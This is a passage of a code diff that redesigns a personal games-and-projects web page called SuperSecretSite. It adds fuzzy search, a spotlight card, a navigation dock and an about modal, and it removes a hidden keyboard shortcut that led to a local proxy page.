+            border-color: rgba(88, 166, 255, 0.45);
+        }
+
+        .socials-label {
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 11px;
+            text-transform: uppercase;
+            letter-spacing: 0.08em;
+            color: var(--text-muted);
+            margin-bottom: 10px;
+        }
+
         .socials-row {
             display: flex;
-            justify-content: center;
-            gap: 15px;
-            margin-bottom: 25px;
+            flex-wrap: wrap;
+            gap: 10px;
+            margin-bottom: 20px;
         }
-        .social-icon {
-            width: 42px; height: 42px;
-            background-color: #1a1a1a;
-            border-radius: 50%;
-            border: 1px solid #333;
-            display: flex; align-items: center; justify-content: center;
-        }
-        .about-section {
-            background-color: #161616;
-            padding: 20px;
-            border-radius: 16px;
-            margin: 0 auto 30px auto;
-            border: 1px solid #333;
-            max-width: 600px;
-        }
-        .footer { margin-top: 40px; font-size: 12px; color: #555; font-family: monospace; }
-        
-        /* Hidden class for search */
-        .hidden { display: none !important; }
 
-        /* NEW UI BUTTON */
-        .new-ui-btn {
-            display: inline-block;
-            margin: 0 auto 22px auto;
-            padding: 10px 26px;
-            background-color: #584dfd;
-            color: #fff;
-            text-decoration: none;
-            font-weight: bold;
-            font-size: 14px;
-            letter-spacing: 0.5px;
-            border-radius: 25px;
-            box-shadow: 0 4px 0 #3b31c2;
-            transition: transform 0.2s, box-shadow 0.2s;
+        .social-icon {
+            width: 42px;
+            height: 42px;
+            border-radius: 13px;
+            background: rgba(255, 255, 255, 0.05);
+            border: 1px solid var(--glass-border);
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            transition: transform 0.18s var(--ease-out-expo), border-color 0.18s ease, background-color 0.18s ease;
         }
-        .new-ui-btn:hover {
-            transform: translateY(-2px);
-            box-shadow: 0 6px 0 #3b31c2;
+
+        .social-icon:hover {
+            transform: translateY(-3px);
+            border-color: var(--accent-blue);
+            background: rgba(108, 99, 255, 0.22);
+        }
+
+        .social-icon img {
+            width: 58%;
+            height: 58%;
+            object-fit: contain;
+        }
+
+        .modal-footer {
+            padding-top: 14px;
+            border-top: 1px solid rgba(255, 255, 255, 0.08);
+            text-align: center;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 11.5px;
+            color: var(--text-muted);
+        }
+
+        /* --- RESPONSIVE --- */
+        @media (max-width: 720px) {
+            .top-hud {
+                padding: 10px;
+            }
+            .search-wrap {
+                order: 3;
+                flex-basis: 100%;
+                max-width: 100%;
+            }
+            .nav-circle {
+                display: none;
+            }
+            .kbd-hints {
+                display: none;
+            }
+            .dock-scroll-btn {
+                display: none;
+            }
+            .dock-tile {
+                width: 62px;
+                height: 62px;
+                border-radius: 16px;
+                padding: 9px;
+            }
+            .dock-tile.active {
+                transform: translate3d(0, -6px, 0) scale(1.1);
+            }
+        }
+
+        @media (prefers-reduced-motion: reduce) {
+            .aurora-orb,
+            .stage-icon-frame {
+                animation: none;
+            }
+            .spotlight-card,
+            .dock-tile,
+            .dock-tooltip,
+            .scrubber-fill,
+            .modal-backdrop,
+            .modal-card,
+            .launch-btn,
+            .hud-btn,
+            .nav-circle,
+            .search-dropdown {
+                transition: none;
+            }
         }
     </style>
 </head>
 <body>
-    <div class="container">
-        <a href="beta.html" class="new-ui-btn">&#127918; Try the new UI!</a>
-        <div class="profile-wrapper">
-            <img src="https://codehs.com/uploads/c69638d51ac51123c4b70ad422b59760" alt="Master Programmer Logo">
-        </div>
-        <h1>SuperSecretSite</h1>
-        <span class="handle">&lt;cjtg999/&gt;</span>
-        <div class="socials-row" id="socialsRow"></div>
-        <div class="about-section">
-            <p>Hello world! I'm a beginning developer turning ideas into clean code. Check out my Games and projects below.
-                <br> Check out this site's code here!  <br> https://github.com/CJTG999/supersecretsite-v2/
+    <!-- Ambient Background -->
+    <div class="ambient-bg" aria-hidden="true">
+        <div class="subtle-grid"></div>
+        <div class="aurora-orb orb-1"></div>
+        <div class="aurora-orb orb-2"></div>
+        <div class="aurora-orb orb-3"></div>
+    </div>
+
+    <div class="app-shell">
+        <!-- 1. TOP HUD BAR -->
+        <header class="top-hud glass">
+            <button type="button" id="brandAboutBtn" class="brand-group" aria-label="Open About and Socials" title="About SuperSecretSite">
+                <span class="brand-avatar">
+                    <img src="https://codehs.com/uploads/c69638d51ac51123c4b70ad422b59760" alt="SuperSecretSite Logo">
+                </span>
+                <span class="brand-title">SuperSecretSite</span>
+            </button>
+
+            <!-- YouTube-Style Smart Search Bar -->
+            <div class="search-wrap" id="searchWrap">
+                <svg class="search-icon" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24" aria-hidden="true">
+                    <path stroke-linecap="round" stroke-linejoin="round" d="M21 21l-4.35-4.35M10.5 18a7.5 7.5 0 100-15 7.5 7.5 0 000 15z"/>
+                </svg>
+                <input
+                    type="text"
+                    id="gameSearch"
+                    placeholder="Search games &amp; projects..."
+                    autocomplete="off"
+                    aria-label="Search games and projects"
+                    aria-autocomplete="list"
+                    aria-expanded="false"
+                    aria-controls="searchDropdownList"
+                >
+                <kbd id="searchKbd" class="search-kbd">/</kbd>
+                <button type="button" id="clearSearchBtn" class="clear-search-btn hidden" aria-label="Clear search" title="Clear search">&times;</button>
+
+                <!-- Floating Smart Suggestions Dropdown -->
+                <div id="searchDropdown" class="search-dropdown glass-strong" aria-hidden="true">
+                    <div class="search-dropdown-header">
+                        <span id="dropdownHeading">Top Picks</span>
+                        <span id="dropdownCount"></span>
+                    </div>
+                    <ul id="searchDropdownList" class="suggestion-list" role="listbox" aria-label="Search suggestions"></ul>
+                    <div id="searchDropdownEmpty" class="search-empty hidden">No matching games or projects found.</div>
+                </div>
+            </div>
+
+            <div class="hud-actions">
+                <button type="button" id="shuffleBtn" class="hud-btn" title="Shuffle (R)" aria-label="Pick a random game">
+                    <svg fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24" aria-hidden="true">
+                        <path stroke-linecap="round" stroke-linejoin="round" d="M16 3h5v5M4 20L21 3M21 16v5h-5M15 15l6 6M4 4l5 5"/>
+                    </svg>
+                    <span>Shuffle</span>
+                </button>
+                <a href="beta.html" class="hud-btn hud-btn-beta">
+                    <span aria-hidden="true">&#128187;</span>
+                    <span>Use the Old UI</span>
+                </a>
+            </div>
+        </header>
+
+        <!-- 2. CENTERED SPOTLIGHT STAGE -->
+        <main id="stageSwipeArea" class="stage-region">
+            <div class="stage-row">
+                <button type="button" id="prevBtn" class="nav-circle glass" aria-label="Previous item" title="Previous (&larr;)">
+                    &#8249;
+                </button>
+
+                <section id="spotlightCard" class="spotlight-card glass" aria-live="polite">
+                    <div class="stage-meta-row">
+                        <span id="stageMeta" class="pill-badge badge-meta">Loading</span>
+                        <span id="stageCounter" class="pill-badge badge-counter">0 / 0</span>
+                    </div>
+
+                    <div class="stage-icon-frame">
+                        <img
+                            id="stageIcon"
+                            src="https://codehs.com/uploads/c69638d51ac51123c4b70ad422b59760"
+                            alt=""
+                        >
+                    </div>
+
+                    <h1 id="stageTitle">Loading Arcade...</h1>
+
+                    <a id="stageLaunchBtn" href="#" class="launch-btn disabled">
+                        <svg width="16" height="16" fill="currentColor" viewBox="0 0 24 24" aria-hidden="true">
+                            <path d="M8 5.14v13.72a1 1 0 001.52.85l10.6-6.86a1 1 0 000-1.7L9.52 4.29A1 1 0 008 5.14z"/>
+                        </svg>
+                        <span id="stageLaunchText">Launch</span>
+                    </a>
+                </section>
+
+                <button type="button" id="nextBtn" class="nav-circle glass" aria-label="Next item" title="Next (&rarr;)">
+                    &#8250;
+                </button>
+            </div>
+
+            <!-- Clickable Progress Scrubber -->
+            <div id="scrubberWrap" class="scrubber-wrap cursor-pointer" role="slider" aria-label="Jump to item position" aria-valuemin="1" aria-valuemax="1" aria-valuenow="1" tabindex="0">
+                <div class="scrubber-track">
+                    <div id="scrubberFill" class="scrubber-fill"></div>
+                </div>
+            </div>
+
+            <!-- Quiet Keyboard Hint Strip -->
+            <div class="kbd-hints" aria-hidden="true">
+                <span><kbd>&larr;</kbd> <kbd>&rarr;</kbd> Browse</span>
+                <span><kbd>Enter</kbd> Launch</span>
+                <span><kbd>/</kbd> Search</span>
+                <span><kbd>R</kbd> Random</span>
+                <span><kbd>Esc</kbd> Close / Clear</span>
+            </div>
+        </main>
+
+        <!-- 3. SMOOTH SCROLLABLE BOTTOM DOCK -->
+        <section class="dock-shell glass-strong" aria-label="Games and projects dock">
+            <button type="button" id="dockScrollLeft" class="dock-scroll-btn" aria-label="Scroll dock left" title="Scroll left">
+                &#8249;
+            </button>
+            <div class="dock-viewport">
+                <div id="dockTrack" class="dock-track"></div>
+            </div>
+            <button type="button" id="dockScrollRight" class="dock-scroll-btn" aria-label="Scroll dock right" title="Scroll right">
+                &#8250;
+            </button>
+        </section>
+    </div>
+
+    <!-- 4. ABOUT & SOCIALS MODAL -->
+    <div id="aboutModal" class="modal-backdrop" role="dialog" aria-modal="true" aria-labelledby="aboutModalTitle" aria-hidden="true">
+        <div class="modal-card glass-strong">
+            <button type="button" id="closeModalBtn" class="modal-close" aria-label="Close modal">&times;</button>
+
+            <div class="modal-profile">
+                <div class="modal-avatar">
+                    <img src="https://codehs.com/uploads/c69638d51ac51123c4b70ad422b59760" alt="Master Programmer Logo">
+                </div>
+                <div>
+                    <h2 id="aboutModalTitle" class="modal-name">SuperSecretSite</h2>
+                    <span class="modal-handle">&lt;cjtg999/&gt;</span>
+                </div>
+            </div>
+
+            <p class="modal-bio">
+                Hello world! I'm a beginning developer turning ideas into clean code. Check out my Games and projects below.
             </p>
-        </div>
-        <div class="search-container">
-            <input type="text" id="gameSearch" placeholder="Search games & projects...">
-        </div>
-        <div class="links-container" id="linksContainer"></div>
-        <div class="footer">
-            &copy; 2026 CJ Shaffer
+
+            <a class="repo-link" href="https://github.com/CJTG999/supersecretsite-v2/" target="_blank" rel="noopener noreferrer">
+                <svg width="15" height="15" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24" style="flex-shrink:0;" aria-hidden="true">
+                    <path stroke-linecap="round" stroke-linejoin="round" d="M10 6H6a2 2 0 00-2 2v10a2 2 0 002 2h10a2 2 0 002-2v-4M14 4h6m0 0v6m0-6L10 14"/>
+                </svg>
+                <span>https://github.com/CJTG999/supersecretsite-v2/</span>
+            </a>
+
+            <div class="socials-label">Socials</div>
+            <div id="socialsRow" class="socials-row"></div>
+
+            <div class="modal-footer">&copy; 2026 CJ Shaffer</div>
         </div>
     </div>
+
     <script>
-        // All cards and socials are loaded from one shared file.
-        async function loadLinks() {
-            const response = await fetch('links.json');
-            if (!response.ok) throw new Error('Could not load links.json');
-            const data = await response.json();
-            const container = document.getElementById('linksContainer');
-            const socials = document.getElementById('socialsRow');
+        (() => {
+            // --- STATE ---
+            let allLinks = [];
+            let activeIndex = 0;
+            let switchTimer = null;
+            let lastWheelTime = 0;
+            let dropdownOpen = false;
+            let dropdownResults = [];
+            let highlightedSuggestionIndex = -1;
+            const WHEEL_COOLDOWN_MS = 180;
+            const MAX_SUGGESTIONS = 8;
+            const EMPTY_PICKS_COUNT = 6;
+            const FALLBACK_ICON = 'https://codehs.com/uploads/c69638d51ac51123c4b70ad422b59760';
 
-            data.socials.forEach(item => {
-                const link = document.createElement('a');
-                link.href = item.href;
-                link.className = 'social-icon';
-                link.title = item.title;
-                const image = document.createElement('img');
-                image.src = item.icon;
-                image.alt = item.alt || item.title;
-                image.style.width = '60%';
-                link.appendChild(image);
-                socials.appendChild(link);
-            });
+            // --- DOM REFS ---
+            const spotlightCard = document.getElementById('spotlightCard');
+            const stageMeta = document.getElementById('stageMeta');
+            const stageCounter = document.getElementById('stageCounter');
+            const stageIcon = document.getElementById('stageIcon');
+            const stageTitle = document.getElementById('stageTitle');
+            const stageLaunchBtn = document.getElementById('stageLaunchBtn');
+            const stageLaunchText = document.getElementById('stageLaunchText');
+            const stageSwipeArea = document.getElementById('stageSwipeArea');
 
-            data.links.forEach(item => {
-                const link = document.createElement('a');
-                link.href = item.href;
-                link.className = 'link-btn';
-                const title = document.createElement('div');
-                title.className = 'game-title';
-                title.textContent = item.title;
-                const image = document.createElement('img');
-                image.src = item.icon;
-                image.className = 'btn-icon';
-                image.alt = '';
-                const action = document.createElement('div');
-                action.className = 'play-now-label';
-                action.textContent = item.meta || 'Launch';
-                link.append(title, image, action);
-                container.appendChild(link);
-            });
+            const prevBtn = document.getElementById('prevBtn');
+            const nextBtn = document.getElementById('nextBtn');
+            const scrubberWrap = document.getElementById('scrubberWrap');
+            const scrubberFill = document.getElementById('scrubberFill');
 
+            const dockTrack = document.getElementById('dockTrack');
+            const dockScrollLeft = document.getElementById('dockScrollLeft');
+            const dockScrollRight = document.getElementById('dockScrollRight');
+
+            const searchWrap = document.getElementById('searchWrap');
             const searchInput = document.getElementById('gameSearch');
-            searchInput.addEventListener('input', () => {
-                const value = searchInput.value.toLowerCase();
-                container.querySelectorAll('.link-btn').forEach(card => {
-                    card.classList.toggle('hidden',
-                        !card.querySelector('.game-title').textContent.toLowerCase().includes(value));
-                });
-            });
-        }
-        loadLinks().catch(error => console.error('SuperSecretSite:', error));
+            const searchKbd = document.getElementById('searchKbd');
+            const clearSearchBtn = document.getElementById('clearSearchBtn');
+            const searchDropdown = document.getElementById('searchDropdown');
+            const dropdownHeading = document.getElementById('dropdownHeading');
+            const dropdownCount = document.getElementById('dropdownCount');
+            const searchDropdownList = document.getElementById('searchDropdownList');
+            const searchDropdownEmpty = document.getElementById('searchDropdownEmpty');
 
-        // SECRET REDIRECT
-        document.addEventListener('keydown', function(event) {
-            if (event.ctrlKey && event.shiftKey && (event.key === 'p' || event.key === 'P')) {
-                event.preventDefault();
-                window.location.href = 'other/nexusproxy/public/index.html';
+            const shuffleBtn = document.getElementById('shuffleBtn');
+            const brandAboutBtn = document.getElementById('brandAboutBtn');
+            const aboutModal = document.getElementById('aboutModal');
+            const closeModalBtn = document.getElementById('closeModalBtn');
+            const socialsRow = document.getElementById('socialsRow');
+
+            // --- SMART RELEVANCE SCORING ---
+            function computeSubsequenceIndices(text, query) {
+                const indices = [];
+                let qIdx = 0;
+                for (let i = 0; i < text.length && qIdx < query.length; i++) {
+                    if (text[i] === query[qIdx]) {
+                        indices.push(i);
+                        qIdx++;
+                    }
+                }
+                return qIdx === query.length ? indices : null;
             }
-        });
+
+            function scoreItem(item, rawQuery) {
+                const q = rawQuery.toLowerCase();
+                const title = (item.title || '').toLowerCase();
+                const meta = (item.meta || '').toLowerCase();
+
+                if (!q) return { score: 1, matchType: 'pick', indices: [] };
+
+                // 1. Exact title match
+                if (title === q) {
+                    const indices = Array.from({ length: title.length }, (_, i) => i);
+                    return { score: 1000, matchType: 'Exact match', indices };
+                }
+
+                // 2. Title starts with query
+                if (title.startsWith(q)) {
+                    const indices = Array.from({ length: q.length }, (_, i) => i);
+                    return { score: 820 - (title.length - q.length) * 0.2, matchType: 'Starts with', indices };
+                }
+
+                // 3. Any word in title starts with query
+                const words = title.split(/[\s\-_':]+/);
+                let offset = 0;
+                for (const word of words) {
+                    const wordPos = title.indexOf(word, offset);
+                    if (word && word.startsWith(q)) {
+                        const indices = Array.from({ length: q.length }, (_, i) => wordPos + i);
+                        return { score: 660 - wordPos * 0.5, matchType: 'Word match', indices };
+                    }
+                    offset = wordPos + word.length;
+                }
+
+                // 4. Title contains substring
+                const subIdx = title.indexOf(q);
+                if (subIdx !== -1) {
+                    const indices = Array.from({ length: q.length }, (_, i) => subIdx + i);
+                    return { score: 480 - subIdx * 0.5, matchType: 'In title', indices };
+                }
+
+                // 5. Meta/category tag matches
+                if (meta && meta.includes(q)) {
+                    return { score: 320, matchType: `Tag: ${item.meta}`, indices: [] };
+                }
+
+                // 6. Fuzzy / subsequence character match (e.g. "fnf" -> "Friday Night Funkin'")
+                const fuzzy = computeSubsequenceIndices(title, q);
+                if (fuzzy) {
+                    // Bonus for tight clusters & matching word initials
+                    let gapPenalty = 0;
+                    for (let i = 1; i < fuzzy.length; i++) {
+                        gapPenalty += (fuzzy[i] - fuzzy[i - 1] - 1);
+                    }
+                    const score = Math.max(80, 240 - gapPenalty * 2.5 - title.length * 0.25);
+                    return { score, matchType: 'Best match', indices: fuzzy };
+                }
+
+                return null;
+            }
+
+            function buildHighlightedTitleFragment(title, indices) {
+                const frag = document.createDocumentFragment();
+                if (!indices || indices.length === 0) {
+                    frag.textContent = title;
+                    return frag;
+                }
+                const set = new Set(indices);
+                let buffer = '';
+                let inMark = false;
+
+                const flush = () => {
+                    if (!buffer) return;
+                    if (inMark) {
+                        const mark = document.createElement('mark');
+                        mark.textContent = buffer;
+                        frag.appendChild(mark);
+                    } else {
+                        frag.appendChild(document.createTextNode(buffer));
+                    }
+                    buffer = '';
+                };
+
+                for (let i = 0; i < title.length; i++) {
+                    const shouldMark = set.has(i);
+                    if (shouldMark !== inMark) {
+                        flush();
+                        inMark = shouldMark;
+                    }
+                    buffer += title[i];
+                }
+                flush();
+                return frag;
+            }
+
+            // --- DROPDOWN CONTROLS ---
+            function openDropdown() {
+                if (allLinks.length === 0) return;
+                dropdownOpen = true;
+                searchDropdown.classList.add('is-open');
+                searchDropdown.setAttribute('aria-hidden', 'false');
+                searchInput.setAttribute('aria-expanded', 'true');
+                renderSuggestions();
+            }
+
+            function closeDropdown() {
+                dropdownOpen = false;
+                highlightedSuggestionIndex = -1;
+                searchDropdown.classList.remove('is-open');
+                searchDropdown.setAttribute('aria-hidden', 'true');
+                searchInput.setAttribute('aria-expanded', 'false');
+                searchInput.removeAttribute('aria-activedescendant');
+            }
+
+            function updateActiveSuggestionHighlight() {
+                const rows = searchDropdownList.querySelectorAll('.suggestion-item');
+                rows.forEach((row, idx) => {
+                    const active = idx === highlightedSuggestionIndex;
+                    row.classList.toggle('is-active', active);
+                    row.setAttribute('aria-selected', String(active));
+                    if (active) {
+                        searchInput.setAttribute('aria-activedescendant', row.id);
+                        row.scrollIntoView({ block: 'nearest' });
+                    }
+                });
+                if (highlightedSuggestionIndex < 0) {
+                    searchInput.removeAttribute('aria-activedescendant');
+                }
+            }
+
+            function selectSuggestion(originalIndex) {
+                if (originalIndex < 0 || originalIndex >= allLinks.length) return;
+                setActiveIndex(originalIndex, { scroll: true, animate: true });
+                closeDropdown();
+                searchInput.blur();
+            }
+
+            function renderSuggestions() {
+                const query = searchInput.value.trim();
+                const hasQuery = query.length > 0;
+                clearSearchBtn.classList.toggle('hidden', !hasQuery);
+                searchKbd.classList.toggle('hidden', hasQuery);
+
+                if (!hasQuery) {
+                    dropdownHeading.textContent = 'Top Picks';
+                    dropdownResults = allLinks
+                        .slice(0, EMPTY_PICKS_COUNT)
+                        .map((item, originalIndex) => ({
+                            item,
+                            originalIndex,
+                            matchType: '',
+                            indices: []
+                        }));
+                    dropdownCount.textContent = dropdownResults.length > 0
+                        ? `${allLinks.length} total`
+                        : '';
+                } else {
+                    dropdownHeading.textContent = 'Best Results';
+                    dropdownResults = allLinks
+                        .map((item, originalIndex) => {
+                            const result = scoreItem(item, query);
+                            return result ? { item, originalIndex, ...result } : null;
+                        })
+                        .filter(Boolean)
+                        .sort((a, b) => b.score - a.score)
+                        .slice(0, MAX_SUGGESTIONS);
+                    dropdownCount.textContent = dropdownResults.length > 0
+                        ? `${dropdownResults.length} shown`
+                        : '0 found';
+                }
+
+                highlightedSuggestionIndex = -1;
+                searchDropdownList.innerHTML = '';
+
+                if (dropdownResults.length === 0) {
+                    searchDropdownEmpty.classList.remove('hidden');
+                    return;
+                }
+                searchDropdownEmpty.classList.add('hidden');
+
+                const fragment = document.createDocumentFragment();
+                dropdownResults.forEach((entry, idx) => {
+                    const { item, originalIndex, matchType, indices } = entry;
+                    const li = document.createElement('li');
+                    li.id = `suggestion-opt-${idx}`;
+                    li.className = 'suggestion-item';
+                    li.setAttribute('role', 'option');
+                    li.setAttribute('aria-selected', 'false');
+
+                    const thumb = document.createElement('div');
+                    thumb.className = 'suggestion-thumb';
+                    const img = document.createElement('img');
+                    img.src = item.icon || FALLBACK_ICON;
+                    img.alt = '';
+                    img.onerror = () => {
+                        img.onerror = null;
+                        img.src = FALLBACK_ICON;
+                    };
+                    thumb.appendChild(img);
+
+                    const body = document.createElement('div');
+                    body.className = 'suggestion-body';
+
+                    const titleEl = document.createElement('div');
+                    titleEl.className = 'suggestion-title';
+                    titleEl.appendChild(buildHighlightedTitleFragment(item.title || 'Untitled', indices));
+                    body.appendChild(titleEl);
+
+                    if (hasQuery && matchType) {
+                        const hint = document.createElement('div');
+                        hint.className = 'suggestion-match-hint';
+                        hint.textContent = matchType;
+                        body.appendChild(hint);
+                    }
+
+                    const metaPill = document.createElement('span');
+                    metaPill.className = 'suggestion-meta';
+                    metaPill.textContent = item.meta || 'Launch';
+
+                    const launchIcon = document.createElement('a');
+                    launchIcon.className = 'suggestion-launch';
+                    launchIcon.href = item.href || '#';
+                    launchIcon.title = `Launch ${item.title}`;
+                    launchIcon.setAttribute('aria-label', `Launch ${item.title}`);
+                    launchIcon.textContent = '↗';
+                    launchIcon.addEventListener('click', (e) => {
+                        e.stopPropagation();
+                    });
+
+                    li.append(thumb, body, metaPill, launchIcon);
+
+                    li.addEventListener('mouseenter', () => {
+                        highlightedSuggestionIndex = idx;
+                        updateActiveSuggestionHighlight();
+                    });
+
+                    li.addEventListener('click', () => {
+                        selectSuggestion(originalIndex);
+                    });
+
+                    fragment.appendChild(li);
+                });
+
+                searchDropdownList.appendChild(fragment);
+            }
+
+            // --- SPOTLIGHT & DOCK ---
+            function updateScrubber() {
+                const total = allLinks.length;
+                if (total <= 0) {
+                    scrubberFill.style.width = '0%';
+                    scrubberWrap.setAttribute('aria-valuemax', '1');
+                    scrubberWrap.setAttribute('aria-valuenow', '0');
+                    return;
+                }
+                const pct = total === 1 ? 100 : ((activeIndex + 1) / total) * 100;
+                scrubberFill.style.width = `${pct}%`;
+                scrubberWrap.setAttribute('aria-valuemax', String(total));
+                scrubberWrap.setAttribute('aria-valuenow', String(activeIndex + 1));
+            }
+
+            function updateSpotlight(animate = true) {
+                const total = allLinks.length;
+
+                if (total === 0) {
+                    stageMeta.textContent = 'Offline';
+                    stageCounter.textContent = '0 / 0';
+                    stageTitle.textContent = 'Unable to load links.json';
+                    stageIcon.src = FALLBACK_ICON;
+                    stageIcon.alt = '';
+                    stageLaunchBtn.href = '#';
+                    stageLaunchBtn.classList.add('disabled');
+                    stageLaunchText.textContent = 'Offline';
+                    updateScrubber();
+                    return;
+                }
+
+                const item = allLinks[activeIndex];
+                const applyContent = () => {
+                    stageMeta.textContent = item.meta || 'Launch';
+                    stageCounter.textContent = `${activeIndex + 1} / ${total}`;
+                    stageTitle.textContent = item.title;
+                    stageIcon.src = item.icon || FALLBACK_ICON;
+                    stageIcon.alt = item.title || '';
+                    stageIcon.onerror = () => {
+                        stageIcon.onerror = null;
+                        stageIcon.src = FALLBACK_ICON;
+                    };
+                    stageLaunchBtn.href = item.href || '#';
+                    stageLaunchBtn.classList.remove('disabled');
+                    stageLaunchText.textContent = item.meta || 'Launch';
+                    updateScrubber();
+                };
+
+                if (!animate) {
+                    clearTimeout(switchTimer);
+                    spotlightCard.classList.remove('is-transitioning');
+                    applyContent();
+                    return;
+                }
+
+                clearTimeout(switchTimer);
+                spotlightCard.classList.add('is-transitioning');
+                switchTimer = setTimeout(() => {
+                    applyContent();
+                    spotlightCard.classList.remove('is-transitioning');
+                }, 125);
+            }
+
+            function renderDock() {
+                dockTrack.innerHTML = '';
+
+                if (allLinks.length === 0) {
+                    const empty = document.createElement('div');
+                    empty.className = 'dock-empty';
+                    empty.textContent = 'Could not load links.json. Please try refreshing.';
+                    dockTrack.appendChild(empty);
+                    return;
+                }
+
+                const fragment = document.createDocumentFragment();
+                allLinks.forEach((item, index) => {
+                    const tile = document.createElement('button');
+                    tile.type = 'button';
+                    tile.className = index === activeIndex ? 'dock-tile active' : 'dock-tile';
+                    tile.setAttribute('aria-label', item.title);
+                    tile.dataset.index = String(index);
+
+                    const img = document.createElement('img');
+                    img.src = item.icon || FALLBACK_ICON;
+                    img.alt = '';
+                    img.loading = 'lazy';
+                    img.onerror = () => {
+                        img.onerror = null;
+                        img.src = FALLBACK_ICON;
+                    };
+
+                    const tooltip = document.createElement('span');
+                    tooltip.className = 'dock-tooltip';
+                    tooltip.textContent = item.title;
+
+                    tile.append(img, tooltip);
+
+                    tile.addEventListener('click', () => {
+                        if (index === activeIndex && item.href) {
+                            window.location.href = item.href;
+                        } else {
+                            setActiveIndex(index, { scroll: true, animate: true });
+                        }
+                    });
+
+                    fragment.appendChild(tile);
+                });
+
+                dockTrack.appendChild(fragment);
+            }
+
+            function setActiveIndex(newIndex, options = { scroll: true, animate: true }) {
+                const total = allLinks.length;
+                if (total === 0) return;
+
+                const next = ((newIndex % total) + total) % total;
+                if (next === activeIndex && !options.force) return;
+                activeIndex = next;
+
+                const tiles = dockTrack.querySelectorAll('.dock-tile');
+                tiles.forEach((tile, idx) => {
+                    tile.classList.toggle('active', idx === activeIndex);
+                });
+
+                if (options.scroll && tiles[activeIndex]) {
+                    tiles[activeIndex].scrollIntoView({
+                        behavior: 'smooth',
+                        inline: 'center',
+                        block: 'nearest'
+                    });
+                }
+
+                updateSpotlight(options.animate !== false);
+            }
+
+            function pickRandom() {
+                if (allLinks.length <= 1) return;
+                let next;
+                do {
+                    next = Math.floor(Math.random() * allLinks.length);
+                } while (next === activeIndex);
+                setActiveIndex(next, { scroll: true, animate: true });
+            }
+
+            // --- MODAL ---
+            function openModal() {
+                closeDropdown();
+                aboutModal.classList.add('is-open');
+                aboutModal.setAttribute('aria-hidden', 'false');
+                closeModalBtn.focus();
+            }
+
+            function closeModal() {
+                aboutModal.classList.remove('is-open');
+                aboutModal.setAttribute('aria-hidden', 'true');
+            }
+
+            // --- SCRUBBER ---
+            function scrubToPointer(clientX) {
+                if (allLinks.length === 0) return;
+                const rect = scrubberWrap.getBoundingClientRect();
+                const ratio = Math.max(0, Math.min(1, (clientX - rect.left) / rect.width));
+                const idx = Math.min(allLinks.length - 1, Math.floor(ratio * allLinks.length));
+                setActiveIndex(idx, { scroll: true, animate: true });
+            }
+
+            scrubberWrap.addEventListener('click', (e) => scrubToPointer(e.clientX));
+
+            // --- EVENT LISTENERS ---
+            prevBtn.addEventListener('click', () => setActiveIndex(activeIndex - 1));
+            nextBtn.addEventListener('click', () => setActiveIndex(activeIndex + 1));
+            shuffleBtn.addEventListener('click', pickRandom);
+
+            dockScrollLeft.addEventListener('click', () => {
+                dockTrack.scrollBy({ left: -280, behavior: 'smooth' });
+            });
+            dockScrollRight.addEventListener('click', () => {
+                dockTrack.scrollBy({ left: 280, behavior: 'smooth' });
+            });
+
+            brandAboutBtn.addEventListener('click', openModal);
+            closeModalBtn.addEventListener('click', closeModal);
+            aboutModal.addEventListener('click', (e) => {
+                if (e.target === aboutModal) closeModal();
+            });
+
+            // Search bar interactions
+            searchInput.addEventListener('focus', openDropdown);
+            searchInput.addEventListener('input', () => {
+                if (!dropdownOpen) openDropdown();
+                else renderSuggestions();
+            });
+
+            clearSearchBtn.addEventListener('click', () => {
+                searchInput.value = '';
+                renderSuggestions();
+                searchInput.focus();
+            });
+
+            document.addEventListener('click', (e) => {
+                if (!searchWrap.contains(e.target)) {
+                    closeDropdown();
+                }
+            });
+
+            // Throttled mouse wheel navigation over Stage or Dock
+            function handleWheelNav(event) {
+                const delta = Math.abs(event.deltaY) >= Math.abs(event.deltaX) ? event.deltaY : event.deltaX;
+                if (Math.abs(delta) < 12) return;
+                event.preventDefault();
+
+                const now = performance.now();
+                if (now - lastWheelTime < WHEEL_COOLDOWN_MS) return;
+                lastWheelTime = now;
+
+                if (delta > 0) setActiveIndex(activeIndex + 1);
+                else setActiveIndex(activeIndex - 1);
+            }
+
+            stageSwipeArea.addEventListener('wheel', handleWheelNav, { passive: false });
+            dockTrack.addEventListener('wheel', handleWheelNav, { passive: false });
+
+            // Touch swipe on Spotlight Stage
+            let touchStartX = 0;
+            stageSwipeArea.addEventListener('touchstart', (e) => {
+                touchStartX = e.changedTouches[0].screenX;
+            }, { passive: true });
+            stageSwipeArea.addEventListener('touchend', (e) => {
+                const delta = e.changedTouches[0].screenX - touchStartX;
+                if (Math.abs(delta) > 48) {
+                    if (delta < 0) setActiveIndex(activeIndex + 1);
+                    else setActiveIndex(activeIndex - 1);
+                }
+            }, { passive: true });
+
+            // Keyboard shortcuts (Dropdown-aware)
+            document.addEventListener('keydown', (event) => {
+                const isSearchFocused = document.activeElement === searchInput;
+                const modalOpen = aboutModal.classList.contains('is-open');
+
+                if (event.key === 'Escape') {
+                    if (modalOpen) {
+                        closeModal();
+                    } else if (dropdownOpen || isSearchFocused) {
+                        closeDropdown();
+                        searchInput.blur();
+                    }
+                    return;
+                }
+
+                // Inside search dropdown
+                if (isSearchFocused && dropdownOpen) {
+                    if (event.key === 'ArrowDown') {
+                        event.preventDefault();
+                        if (dropdownResults.length > 0) {
+                            highlightedSuggestionIndex = (highlightedSuggestionIndex + 1) % dropdownResults.length;
+                            updateActiveSuggestionHighlight();
+                        }
+                        return;
+                    }
+                    if (event.key === 'ArrowUp') {
+                        event.preventDefault();
+                        if (dropdownResults.length > 0) {
+                            highlightedSuggestionIndex =
+                                highlightedSuggestionIndex <= 0
+                                    ? dropdownResults.length - 1
+                                    : highlightedSuggestionIndex - 1;
+                            updateActiveSuggestionHighlight();
+                        }
+                        return;
+                    }
+                    if (event.key === 'Enter') {
+                        if (dropdownResults.length > 0) {
+                            event.preventDefault();
+                            const pick = highlightedSuggestionIndex >= 0 ? highlightedSuggestionIndex : 0;
+                            selectSuggestion(dropdownResults[pick].originalIndex);
+                        }
+                        return;
+                    }
+                }
+
+                if (event.key === '/' && !isSearchFocused && !modalOpen) {
+                    event.preventDefault();
+                    searchInput.focus();
+                    return;
+                }
+
